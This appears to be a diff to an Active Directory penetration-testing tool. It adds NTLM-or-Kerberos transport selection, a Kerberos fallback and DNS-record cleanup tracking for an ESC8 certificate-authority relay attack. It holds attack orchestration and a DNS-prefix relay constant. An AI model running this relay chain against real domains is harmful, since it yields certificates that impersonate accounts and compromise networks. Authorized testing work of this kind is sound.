@@ -3,6 +3,7 @@
 from __future__ import annotations
 
 import asyncio
+import os
 from dataclasses import dataclass
 from pathlib import Path
 from typing import Any
@@ -12,7 +13,12 @@ from aiosmb.commons.connection.factory import SMBConnectionFactory
 from adscan_core.async_bridge import cancel_and_settle
 from adscan_core.rich_output import print_info_debug
 from adscan_internal.rich_output import mark_sensitive, print_info
-from adscan_internal.services.adcs.esc_cleanup import register_issued_certificate
+from adscan_internal.services.adcs.esc_cleanup import (
+    issued_certificate_cleanup_line,
+    register_issued_certificate,
+    plan_relay_dns_record,
+    settle_relay_dns_record,
+)
 from adscan_internal.services.adcs.esc_types import EscConfig, EscResult
 from adscan_internal.services.listener_ip import (
     ListenerIpSelection,
@@ -56,6 +62,177 @@ _SMB_PORT = 445
 # without needing a computer account or SPN write.
 # Reference: mayfly277 blog / krbrelayx GOAD ESC8 walkthrough
 _CRED_MARSHAL_SUFFIX = "1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAYBAAAA"
+
+#: Operator override for the ESC8 relay transport. ``auto`` / unset = posture-driven
+#: (the default); ``ntlm`` / ``kerberos`` force a transport for a run.
+ESC8_RELAY_TRANSPORT_ENV = "ADSCAN_ESC8_RELAY_TRANSPORT"
+
+
+def resolve_esc8_relay_use_kerberos(domains_data: Any, *, domain: str) -> bool:
+    """Choose the ESC8 relay transport: Kerberos when NTLM is disabled, else NTLM.
+
+    Posture-driven through the existing NTLM accessor (``auth_posture_service.
+    get_ntlm_status``), never a new probe or a local retry: a domain whose detected
+    posture says NTLM is ``likely_disabled`` relays the coerced authentication over
+    Kerberos (the DNS-prefix / opaque-blob relay); ``likely_enabled`` and UNKNOWN
+    keep the classic NTLM default, so ADscan never forces Kerberos on a guess and the
+    reactive posture system learns NTLM-disabled on the first real signal.
+
+    An operator can override per run with ``ADSCAN_ESC8_RELAY_TRANSPORT=ntlm|kerberos``
+    (``auto`` / unset = posture). Kerberos relay applies to ESC8 only — ESC11 (MS-ICPR
+    over RPC) has no Kerberos relay variant.
+    """
+    override = str(os.environ.get(ESC8_RELAY_TRANSPORT_ENV, "")).strip().lower()
+    if override in {"kerberos", "krb"}:
+        return True
+    if override == "ntlm":
+        return False
+    from adscan_internal.services.auth_posture_service import get_ntlm_status
+
+    return get_ntlm_status(domains_data, domain=domain) == "likely_disabled"
+
+
+#: Strong, unambiguous markers that a relayed NTLM authentication was refused
+#: because NTLM is disabled (SSP collapse), NOT a target-side or credential
+#: error. Deliberately NARROWER than ``smb_transport._NTLM_BLOCKED_MARKERS``:
+#: it omits ``STATUS_LOGON_FAILURE`` (a wrong-credential answer, which for a
+#: relay would be a target-side refusal) and bare ``NTLMSSP`` (too generic), so
+#: the reactive Kerberos fallback never fires on an unrelated failure.
+_ESC8_NTLM_BLOCKED_MARKERS = (
+    "STATUS_NTLM_BLOCKED",
+    "NTLM_BLOCKED",
+    "SEC_E_UNSUPPORTED_FUNCTION",
+    "0X80090302",
+    "STATUS_NOT_SUPPORTED",
+)
+
+
+def esc8_ntlm_relay_blocked(result: EscResult) -> bool:
+    """Whether an ESC8 NTLM relay failed specifically because NTLM is disabled.
+
+    Conservative by design (Exposure-Validation): returns ``True`` only when the
+    relay's recorded error text carries a strong NTLM-disabled marker. A
+    target-side refusal (the CA denied the template, the request was refused), a
+    coercion that never called back, or a listener problem is NOT NTLM-blocked and
+    must never trigger the Kerberos fallback.
+    """
+    if result is None or result.success:
+        return False
+    texts: list[str] = [str(result.error or "")]
+    ev = getattr(result, "evidence", None)
+    if isinstance(ev, dict):
+        relay_errors = ev.get("relay_errors")
+        if isinstance(relay_errors, (list, tuple)):
+            texts.extend(str(item) for item in relay_errors if item)
+    haystack = " ".join(texts).upper()
+    return any(marker in haystack for marker in _ESC8_NTLM_BLOCKED_MARKERS)
+
+
+def _emit_esc8_ntlm_blocked_posture(config: EscConfig) -> None:
+    """Teach the domain that NTLM is disabled, from an ESC8 relay observation.
+
+    Routes the signal through the SAME posture sink the transports use
+    (``make_workspace_posture_sink`` over the shell's ``domains_data``), so a
+    later step reads ``NTLM_AUTHENTICATION=DISABLED`` instead of re-discovering
+    it. Best-effort: never raises, and a missing shell is a silent no-op.
+    """
+    shell = getattr(config, "shell", None)
+    domains_data = getattr(shell, "domains_data", None)
+    if not isinstance(domains_data, dict):
+        return
+    try:
+        from datetime import datetime, timezone
+
+        from adscan_internal.services.domain_posture import (
+            ConstraintCategory,
+            PostureSignal,
+            SignalConfidence,
+            TriState,
+        )
+        from adscan_internal.services.posture_sink import make_workspace_posture_sink
+
+        sink = make_workspace_posture_sink(domains_data)
+        sink(
+            PostureSignal(
+                domain=str(config.domain or ""),
+                category=ConstraintCategory.NTLM_AUTHENTICATION,
+                state=TriState.DISABLED,
+                confidence=SignalConfidence.HIGH,
+                source="adcs_esc8_relay",
+                signal_code="NTLM_REJECTED_VIA_ESC8_RELAY",
+                message=(
+                    "ESC8 relay saw the coerced NTLM authentication refused as "
+                    "disabled by policy; retrying over Kerberos"
+                ),
+                protocol="http",
+                observed_at=datetime.now(timezone.utc),
+            )
+        )
+    except Exception as exc:  # noqa: BLE001 — posture telemetry must not break the step.
+        from adscan_core import telemetry
+        from adscan_core.rich_output import print_exception
+
+        telemetry.capture_exception(exc)
+        print_exception(exception=exc)
+
+
+def _esc8_attempt_record(transport: str, result: EscResult) -> dict[str, Any]:
+    """One entry of the per-step ESC8 relay-attempt log (transport + outcome)."""
+    return {
+        "transport": transport,
+        "status": "success" if result.success else "failed",
+        "reason": str(result.error or "") if not result.success else "",
+    }
+
+
+async def run_esc8_native(config: EscConfig) -> EscResult:
+    """Run ESC8 with posture-driven transport and a reactive Kerberos fallback.
+
+    * ``use_kerberos=True`` (posture already chose Kerberos) → the Kerberos
+      variant directly.
+    * Otherwise the NTLM relay first. If it succeeds, or fails for any reason
+      other than NTLM being disabled, that result stands.
+    * If the NTLM relay fails BECAUSE NTLM is disabled (``esc8_ntlm_relay_blocked``)
+      AND the policy allows the Kerberos variant
+      (``config.esc8_allow_kerberos_fallback``), the domain learns NTLM is
+      disabled (posture sink) and the step retries ONCE over Kerberos, under the
+      same step. Both attempts are recorded on the result
+      (``evidence['esc8_relay_attempts']``).
+    * If NTLM is disabled but the policy refuses the Kerberos variant, the NTLM
+      result stands as an honest "attempted" and carries why the fallback did
+      not run.
+    """
+    if config.use_kerberos:
+        result = await run_esc8_krb(config)
+        result.evidence["esc8_relay_attempts"] = [_esc8_attempt_record("kerberos", result)]
+        return result
+
+    ntlm_result = await run_esc8(config)
+    attempts = [_esc8_attempt_record("ntlm", ntlm_result)]
+    if ntlm_result.success or not esc8_ntlm_relay_blocked(ntlm_result):
+        ntlm_result.evidence["esc8_relay_attempts"] = attempts
+        return ntlm_result
+
+    # NTLM is disabled on the target. Teach the domain either way.
+    _emit_esc8_ntlm_blocked_posture(config)
+    if not config.esc8_allow_kerberos_fallback:
+        ntlm_result.evidence["esc8_relay_attempts"] = attempts
+        ntlm_result.evidence["esc8_kerberos_fallback"] = "refused_by_policy"
+        ntlm_result.error = (
+            "NTLM is disabled on the target and the scan policy refuses the ESC8 "
+            "Kerberos relay variant (it writes a DNS record), so the relay could "
+            "not proceed."
+        )
+        return ntlm_result
+
+    print_info(
+        "ESC8: the NTLM relay was refused because NTLM is disabled; "
+        "retrying over Kerberos."
+    )
+    krb_result = await run_esc8_krb(config)
+    attempts.append(_esc8_attempt_record("kerberos", krb_result))
+    krb_result.evidence["esc8_relay_attempts"] = attempts
+    return krb_result
 
 
 # Honest, client-safe abort reasons for a non-viable ESC8 avenue. These are the
@@ -209,14 +386,17 @@ async def _resolve_esc8_scheme(config: EscConfig) -> _Esc8SchemeDecision:
     return _Esc8SchemeDecision(scheme="http", port=_HTTP_PORT)
 
 
-def _stamp_esc8_transport(result: EscResult, decision: _Esc8SchemeDecision) -> EscResult:
-    """Record the observed ESC8 transport + EPA on the result evidence (SSOT).
+def _stamp_esc8_transport(
+    result: EscResult, decision: _Esc8SchemeDecision, *, relay_auth: str
+) -> EscResult:
+    """Record the observed ESC8 transport + EPA + relay auth on the result (SSOT).
 
     Stamped at this ONE seam so the persisted ESC8 finding — and the report /
     web CTEM remediation derived from it — carries the exact vector the relay
-    used and the observed channel-binding state, never a generic guess. Best
-    effort: never mutate a caller-supplied evidence identity into something the
-    downstream reader cannot parse.
+    used (the certsrv scheme, the observed channel-binding state, and WHICH
+    authentication protocol the coerced authentication was relayed over), never a
+    generic guess. Best effort: never mutate a caller-supplied evidence identity
+    into something the downstream reader cannot parse.
     """
 
     from adscan_core.reporting.adcs_esc8_transport import (
@@ -231,6 +411,7 @@ def _stamp_esc8_transport(result: EscResult, decision: _Esc8SchemeDecision) -> E
         http_available=decision.http_available,
         https_available=decision.https_available,
         epa_enforced=decision.epa_enforced,
+        relay_auth=relay_auth,
     )
     return result
 
@@ -312,7 +493,7 @@ async def run_esc8(config: EscConfig) -> EscResult:
         technique="ESC8",
         fallback_error="ESC8 relay did not issue a certificate",
     )
-    return _stamp_esc8_transport(esc_result, decision)
+    return _stamp_esc8_transport(esc_result, decision, relay_auth="ntlm")
 
 
 async def run_esc11(config: EscConfig) -> EscResult:
@@ -490,11 +671,70 @@ async def run_esc8_krb(config: EscConfig) -> EscResult:
         )
     )
 
-    async with adidns_a_record_scope(dns_cfg, relay_name, listener_host):
-        await asyncio.sleep(60)  # Windows DNS needs ~60s to propagate ADIDNS records from LDAP
-        result = await _run_adcs_smb_krb_relay_chain(
-            config, listener_host, relay_name, relay_fqdn, krb_target
+    # The Kerberos relay writes an ADIDNS A record (the DNS-prefix alias). Unlike
+    # the NTLM path (which writes no DNS record), this is a durable directory
+    # mutation, so it goes through the write-ahead protocol: recorded BEFORE the
+    # write, confirmed once the record exists, and settled by the RAII scope's
+    # revert from a confirming re-read. A session killed mid-capture leaves the
+    # record for the next session to resolve. See esc_cleanup.
+    from adscan_internal.services.write_intent import (  # noqa: PLC0415
+        WriteIntentNotPersisted,
+    )
+
+    try:
+        dns_intent = plan_relay_dns_record(
+            config.shell,
+            domain=config.domain,
+            technique="ADCSESC8: Kerberos relay DNS alias",
+            fqdn=relay_fqdn,
+            zone=config.domain,
+            exec_username=config.username,
+            exec_password=config.effective_secret or "",
         )
+    except WriteIntentNotPersisted as exc:
+        return EscResult(
+            success=False,
+            esc=8,
+            error=(
+                "ESC8 Kerberos relay not run: the DNS record it needs could not be "
+                f"recorded before the write ({exc})"
+            ),
+            evidence={"coercion_attempted": False},
+        )
+
+    def _settle_relay_dns(confirmed: bool, record) -> None:
+        settle_relay_dns_record(
+            config.shell,
+            dns_intent.change_id,
+            deleted=confirmed,
+            fqdn=getattr(record, "fqdn", relay_fqdn),
+            node_dn=getattr(record, "node_dn", ""),
+            reverter=config.username or "",
+        )
+
+    record_added = False
+    try:
+        async with adidns_a_record_scope(
+            dns_cfg, relay_name, listener_host, on_revert=_settle_relay_dns
+        ):
+            record_added = True
+            dns_intent.applied()
+            await asyncio.sleep(60)  # Windows DNS needs ~60s to propagate ADIDNS records from LDAP
+            result = await _run_adcs_smb_krb_relay_chain(
+                config, listener_host, relay_name, relay_fqdn, krb_target
+            )
+    except RuntimeError:
+        # The directory refused the record (``adidns_add_a_record`` raises
+        # RuntimeError for a refused add): nothing was written.
+        if not record_added:
+            dns_intent.not_applied()
+        raise
+    except BaseException:
+        # Any other failure before the record was confirmed may have landed it:
+        # the record stays an intent for the next session to resolve.
+        if not record_added:
+            dns_intent.mark_outcome_unknown()
+        raise
 
     esc_result = _relay_result_to_esc(
         result,
@@ -503,7 +743,7 @@ async def run_esc8_krb(config: EscConfig) -> EscResult:
         technique="ESC8-KRB",
         fallback_error="ESC8 Kerberos relay did not issue a certificate",
     )
-    return _stamp_esc8_transport(esc_result, decision)
+    return _stamp_esc8_transport(esc_result, decision, relay_auth="kerberos")
 
 
 async def _run_adcs_smb_krb_relay_chain(
@@ -693,15 +933,16 @@ class _KrbRelayChainResult:
 
 def _disclose_issued_certificate(
     config: EscConfig, relay_item, *, technique: str, pfx_path: str | None
-) -> None:
+) -> str | None:
     """Record a relay-issued certificate in the environment-change ledger.
 
     Called the instant the relay returns a certificate, before any further work:
     the certificate already exists in the client's CA at that point, so the
     disclosure must survive a scan that is interrupted a second later.
+    Returns the ledger ``change_id`` (``None`` without a ledger).
     """
     metadata = relay_item.metadata or {}
-    register_issued_certificate(
+    return register_issued_certificate(
         config.shell,
         domain=config.domain,
         technique=f"ADCS{technique}: certificate issued through a relayed authentication",
@@ -770,11 +1011,12 @@ def _relay_result_to_esc(
 
     if first_success is not None:
         pfx_path = first_success.artifact_paths[0] if first_success.artifact_paths else None
-        _disclose_issued_certificate(
+        change_id = _disclose_issued_certificate(
             config, first_success, technique=technique, pfx_path=pfx_path
         )
         if pfx_path:
             print_relay_cert_result(
+                cleanup_line=issued_certificate_cleanup_line(config.shell, change_id),
                 technique=technique,
                 principal=first_success.principal,
                 pfx_path=pfx_path,
@@ -832,11 +1074,12 @@ def _relay_chain_to_esc_result(
         pfx_path = (
             first_success.artifact_paths[0] if first_success.artifact_paths else None
         )
-        _disclose_issued_certificate(
+        change_id = _disclose_issued_certificate(
             config, first_success, technique=technique, pfx_path=pfx_path
         )
         if pfx_path:
             print_relay_cert_result(
+                cleanup_line=issued_certificate_cleanup_line(config.shell, change_id),
                 technique=technique,
                 principal=first_success.principal,
                 pfx_path=pfx_path,
